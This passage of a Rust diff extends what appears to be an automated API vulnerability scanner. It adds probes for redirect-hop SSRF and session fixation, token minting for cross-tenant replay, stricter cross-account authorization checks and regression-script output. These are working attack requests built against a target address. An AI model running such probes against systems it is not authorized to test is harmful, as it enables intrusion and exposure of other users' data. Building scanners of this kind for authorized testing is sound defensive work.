                 category: Some("ssrf".to_string()),
                 evidence_refs: Vec::new(),
+                chain_setup: Vec::new(),
                 retest: Some(RetestTarget {
                     address,
                     owner_request,
@@ -1485,6 +2320,63 @@ fn probe_candidate_route(
                 Some(finding),
             ));
         }
+        // 5.5 Redirect-hop SSRF: direct internal URL is denied, but a harvested public redirect
+        // endpoint is followed into internal-only targets (uses the real target `address` port).
+        if !harvested.redirect_paths.is_empty() && !matches!(cross_status, Some(200)) {
+            for redirect_path in harvested.redirect_paths.iter().take(3) {
+                let hop_payload = format!(r#"{{"url":"http://{address}{redirect_path}"}}"#);
+                let hop_req = build_wire_request(
+                    &candidate.method,
+                    address,
+                    &candidate.probe_path,
+                    Some(actor_a_header),
+                    Some(&hop_payload),
+                )?;
+                let hop_resp = replay_request(address, &hop_req)?;
+                if http_status(&hop_resp) != Some(200) {
+                    continue;
+                }
+                let hop_body = http_body(&hop_resp).trim();
+                if hop_body.is_empty() || !body_looks_sensitive(hop_body) {
+                    continue;
+                }
+                let title = title_override.map(ToString::to_string).unwrap_or_else(|| {
+                    format!(
+                        "Redirect-hop SSRF on {} {}: public redirect {redirect_path} chains into internal-only secrets",
+                        candidate.method, candidate.probe_path
+                    )
+                });
+                let finding = Finding {
+                    title,
+                    request: hop_req,
+                    response: hop_resp,
+                    source: candidate.source.clone(),
+                    line: candidate.line,
+                    severity: Some("high".to_string()),
+                    category: Some("ssrf_redirect_hop".to_string()),
+                    evidence_refs: Vec::new(),
+                    chain_setup: Vec::new(),
+                    retest: Some(RetestTarget {
+                        address,
+                        owner_request: owner_request.clone(),
+                    }),
+                };
+                return Ok((
+                    RouteProbeSummary {
+                        method: candidate.method.clone(),
+                        path: candidate.probe_path.clone(),
+                        source: candidate.source.clone(),
+                        line: candidate.line,
+                        cross_user_status: Some(200),
+                        owner_status,
+                        verdict: "exposed",
+                        oracle: "ssrf_redirect_hop",
+                    },
+                    Some(finding),
+                ));
+            }
+        }
+
         return Ok((
             RouteProbeSummary {
                 method: candidate.method.clone(),
@@ -1591,7 +2483,12 @@ fn probe_candidate_route(
                 }
             }
 
-            if owner_status == Some(200)
+            // Strict guard: cross-account mutation BOLA only applies to object-targeted routes
+            // (path params identify the victim object). Param-less self-referential endpoints
+            // (e.g. /account/email) mutate the caller's own resource and are handled by the
+            // class-specific oracles (cookie CSRF, race, mass assignment) instead.
+            if candidate.has_param
+                && owner_status == Some(200)
                 && cross_status == Some(200)
                 && !cross_body.is_empty()
                 && matches!(unauth_status, Some(401 | 403))
@@ -1611,6 +2508,7 @@ fn probe_candidate_route(
                     severity: Some("high".to_string()),
                     category: Some("bola_mutation".to_string()),
                     evidence_refs: Vec::new(),
+                    chain_setup: Vec::new(),
                     retest: Some(RetestTarget {
                         address,
                         owner_request,
@@ -1759,6 +2657,7 @@ fn probe_candidate_route(
                     severity: Some("high".to_string()),
                     category: Some("unauthenticated_exposure".to_string()),
                     evidence_refs: Vec::new(),
+                    chain_setup: Vec::new(),
                     retest: Some(RetestTarget {
                         address,
                         owner_request,
@@ -1779,38 +2678,50 @@ fn probe_candidate_route(
                 ));
             }
 
-            let title = title_override
-                .map(ToString::to_string)
-                .unwrap_or_else(|| {
-                    format!("Cross-account authorization bypass on GET {probe_path}")
-                });
-            let finding = Finding {
-                title,
-                request: cross_request,
-                response: cross_response,
-                source: candidate.source.clone(),
-                line: candidate.line,
-                severity: Some("high".to_string()),
-                category: Some("bola".to_string()),
-                evidence_refs: Vec::new(),
-                retest: Some(RetestTarget {
-                    address,
-                    owner_request,
-                }),
-            };
-            return Ok((
-                RouteProbeSummary {
-                    method: "GET".to_string(),
-                    path: probe_path,
+            // Strict victim-leak guard: only label cross-account BOLA when the probe actually
+            // targets a victim object (path params) AND the cross-user response provably leaks
+            // victim data (identical body to the owner's, the victim object id echoed back, or
+            // the victim owner identifier present). Param-less self-referential or per-user
+            // endpoints fall through to a neutral verdict instead of a shallow `200 == 200` label.
+            let terminal_id = probe_path.rsplit('/').next().unwrap_or("");
+            let victim_leak = cross_body == owner_body
+                || (!terminal_id.is_empty() && terminal_id.len() >= 2 && cross_body.contains(terminal_id))
+                || owner_id.as_deref().is_some_and(|oid| !oid.is_empty() && cross_body.contains(oid));
+            if candidate.has_param && victim_leak {
+                let title = title_override
+                    .map(ToString::to_string)
+                    .unwrap_or_else(|| {
+                        format!("Cross-account authorization bypass on GET {probe_path}")
+                    });
+                let finding = Finding {
+                    title,
+                    request: cross_request,
+                    response: cross_response,
                     source: candidate.source.clone(),
                     line: candidate.line,
-                    cross_user_status: cross_status,
-                    owner_status,
-                    verdict: "exposed",
-                    oracle: "bola",
-                },
-                Some(finding),
-            ));
+                    severity: Some("high".to_string()),
+                    category: Some("bola".to_string()),
+                    evidence_refs: Vec::new(),
+                    chain_setup: Vec::new(),
+                    retest: Some(RetestTarget {
+                        address,
+                        owner_request,
+                    }),
+                };
+                return Ok((
+                    RouteProbeSummary {
+                        method: "GET".to_string(),
+                        path: probe_path,
+                        source: candidate.source.clone(),
+                        line: candidate.line,
+                        cross_user_status: cross_status,
+                        owner_status,
+                        verdict: "exposed",
+                        oracle: "bola",
+                    },
+                    Some(finding),
+                ));
+            }
         }
 
         let verdict = match (cross_status, owner_status) {
@@ -1917,6 +2828,7 @@ pub fn run_attack(
             probes: Vec::new(),
             findings: Vec::new(),
             summary: "No matching HTTP routes discovered to probe.".to_string(),
+            regression_scripts: Vec::new(),
         });
     }
 
@@ -1928,6 +2840,178 @@ pub fn run_attack(
         actor_a_id.as_deref(),
         owner_b_id.as_deref(),
     );
+
+    // --- Chained-exploit priming: capture session cookies (session fixation probe) and mint
+    // opaque cursors/tokens before the probe loop so chained oracles can replay them. ---
+    let mut primed_findings = Vec::new();
+    {
+        let actor_a_id_string = actor_a_id.clone().unwrap_or_default();
+
+        // 1. Session fixation probe: login-like endpoints that accept a caller-selected session id
+        for c in &candidates {
+            if c.method != "POST" {
+                continue;
+            }
+            let lp = c.pattern.to_ascii_lowercase();
+            if !(lp.contains("login") || lp.contains("/session")) || lp.contains("logout") {
+                continue;
+            }
+            let uniq = std::time::SystemTime::now()
+                .duration_since(std::time::UNIX_EPOCH)
+                .map(|d| d.as_secs() % 1_000_000)
+                .unwrap_or(0);
+            let sid = format!("augustsess{uniq}");
+            let payload = format!(
+                r#"{{"user":"{id}","username":"{id}","email":"{id}","session_id":"{sid}","sid":"{sid}","password":"august-invalid-credential"}}"#,
+                id = actor_a_id_string
+            );
+            let Ok(login_req) = build_wire_request("POST", address, &c.probe_path, Some(actor_a_header), Some(&payload)) else {
+                continue;
+            };
+            let Ok(login_resp) = replay_request(address, &login_req) else {
+                continue;
+            };
+            if !matches!(http_status(&login_resp), Some(200..=299)) {
+                continue;
+            }
+            let header_zone = login_resp.split("\r\n\r\n").next().unwrap_or("");
+            let mut captured: Vec<(String, String)> = Vec::new();
+            for line in header_zone.lines() {
+                let lower_line = line.to_ascii_lowercase();
+                if lower_line.starts_with("set-cookie:")
+                    && let Some(rest) = line.split_once(':').map(|(_, v)| v)
+                    && let Some(pair) = rest.trim().split(';').next()
+                    && let Some((name, value)) = pair.split_once('=')
+                {
+                    captured.push((name.trim().to_string(), value.trim().to_string()));
+                }
+            }
+            if captured.is_empty() {
+                continue;
+            }
+            for pair in &captured {
+                if !harvested.session_cookies.contains(pair) {
+                    harvested.session_cookies.push(pair.clone());
+                }
+            }
+            if !harvested.login_requests.contains(&login_req) {
+                harvested.login_requests.push(login_req.clone());
+            }
+
+            // Verify fixation: the server must echo the caller-selected session id verbatim in
+            // Set-Cookie (not rotate to a fresh random id), AND a cookie-only request on an
+            // auth-required route must succeed while the identical anonymous request is denied.
+            let echoed_caller_sid = captured.iter().any(|(_, v)| v == &sid);
+            let cookie_joined = harvested
+                .session_cookies
+                .iter()
+                .map(|(k, v)| format!("{k}={v}"))
+                .collect::<Vec<_>>()
+                .join("; ");
+            let mut fixation_verified = false;
+            let mut fixation_baseline_req: Option<String> = None;
+            if echoed_caller_sid {
+                for gc in candidates
+                    .iter()
+                    .filter(|g| g.method == "GET" && !g.has_param && !is_public_health_like(&g.probe_path))
+                    .take(6)
+                {
+                    let Ok(anon_req) = build_wire_request("GET", address, &gc.probe_path, None, None) else {
+                        continue;
+                    };
+                    let anon_status = replay_request(address, &anon_req)
+                        .ok()
+                        .and_then(|r| http_status(&r));
+                    if !matches!(anon_status, Some(401 | 403)) {
+                        continue;
+                    }
+                    let cookie_status = build_wire_request_with_headers(
+                        "GET",
+                        address,
+                        &gc.probe_path,
+                        &[("Cookie", cookie_joined.as_str())],
+                        None,
+                    )
+                    .ok()
+                    .and_then(|r| replay_request(address, &r).ok())
+                    .and_then(|r| http_status(&r));
+                    if matches!(cookie_status, Some(200..=299)) {
+                        fixation_verified = true;
+                        fixation_baseline_req = Some(anon_req);
+                        break;
+                    }
+                }
+            }
+
+            if fixation_verified {
+                let fixation_finding = Finding {
+                    title: format!(
+                        "Session fixation on POST {}: caller-selected session id accepted without credential verification and never rotated",
+                        c.probe_path
+                    ),
+                    request: login_req.clone(),
+                    response: login_resp.clone(),
+                    source: c.source.clone(),
+                    line: c.line,
+                    severity: Some("high".to_string()),
+                    category: Some("session_fixation".to_string()),
+                    evidence_refs: Vec::new(),
+                    chain_setup: Vec::new(),
+                    retest: Some(RetestTarget {
+                        address,
+                        owner_request: fixation_baseline_req.unwrap_or(login_req),
+                    }),
+                };
+                primed_findings.push(fixation_finding);
+            }
+            break;
+        }
+
+        // 2. Opaque cursor/token minting on token-creation endpoints (chained cross-tenant replay)
+        for c in &candidates {
+            if c.method != "POST" {
+                continue;
+            }
+            let lp = c.pattern.to_ascii_lowercase();
+            if !(lp.contains("token") || lp.contains("api-key") || lp.contains("apikey") || lp.contains("cursor")) {
+                continue;
+            }
+            if lp.contains("login") || lp.contains("/session") {
+                continue;
+            }
+            let tenant = actor_a_id
+                .as_deref()
+                .and_then(|id| harvested.actor_tenants.get(id))
+                .cloned()
+                .or_else(|| harvested.slugs.first().cloned())
+                .unwrap_or_else(|| "alpha".to_string());
+            let mint_path = substitute_tenant_leaf_path(&c.pattern, &tenant, sample_id);
+            let Ok(mint_req) = build_wire_request("POST", address, &mint_path, Some(actor_a_header), Some("{}")) else {
+                continue;
+            };
+            let Ok(mint_resp) = replay_request(address, &mint_req) else {
+                continue;
+            };
+            if !matches!(http_status(&mint_resp), Some(200..=299)) {
+                continue;
+            }
+            let mint_body = http_body(&mint_resp).trim();
+            let mut minted_any = false;
+            for key in ["cursor", "token", "api_key", "apikey", "access_token", "key"] {
+                if let Some(tok) = extract_json_string_field(mint_body, key)
+                    && tok.len() >= 8
+                    && tok.len() <= 256
+                    && !harvested.minted_tokens.contains(&tok)
+                {
+                    harvested.minted_tokens.push(tok);
+                    minted_any = true;
+                }
+            }
+            if minted_any && !harvested.mint_requests.contains(&mint_req) {
+                harvested.mint_requests.push(mint_req);
+            }
+        }
+    }
 
     let model_note = if !offline
         && let Some(creds) = credentials
@@ -1956,8 +3040,17 @@ pub fn run_attack(
     let routes_discovered = candidates.len();
     let mut probes = Vec::new();
     let mut findings = Vec::new();
-    let mut unused_b_map = BTreeMap::<String, usize>::new();
-    let _ = &mut unused_b_map;
+    for primed in primed_findings {
+        append_trajectory(
+            &canonical_root,
+            "exploit_verified",
+            &primed,
+            Some(200),
+            Some(200),
+            None,
+        )?;
+        findings.push(primed);
+    }
 
     for candidate in &candidates {
         let (probe_summary, maybe_finding) = probe_candidate_route(
@@ -1991,9 +3084,15 @@ pub fn run_attack(
 
     let mut primary_finding_path = None;
     let mut findings_list_path = None;
+    let mut regression_scripts = Vec::new();
     if let Some(first_finding) = findings.first() {
         primary_finding_path = Some(save_finding(&canonical_root, first_finding)?);
         findings_list_path = Some(save_findings_list(&canonical_root, &findings)?);
+        for finding in &findings {
+            if let Ok(script_path) = write_regression_script(&canonical_root, finding) {
+                regression_scripts.push(script_path);
+            }
+        }
     }
 
     let exposed_count = findings.len();
@@ -2021,6 +3120,7 @@ pub fn run_attack(
         probes,
         findings,
         summary,
+        regression_scripts,
     })
 }
 
@@ -2252,6 +3352,7 @@ pub fn run_sandbox_attack(
             probes: Vec::new(),
             findings: Vec::new(),
             summary: "No matching GET routes discovered for remote sandbox probe.".to_string(),
+            regression_scripts: Vec::new(),
         });
     }
 
@@ -2293,6 +3394,7 @@ pub fn run_sandbox_attack(
                     severity: Some("high".to_string()),
                     category: Some("bola".to_string()),
                     evidence_refs: Vec::new(),
+                    chain_setup: Vec::new(),
                     retest: None,
                 };
                 append_trajectory(
@@ -2373,5 +3475,6 @@ pub fn run_sandbox_attack(
                 sbx.id
             )
         },
+        regression_scripts: Vec::new(),
     })
 }
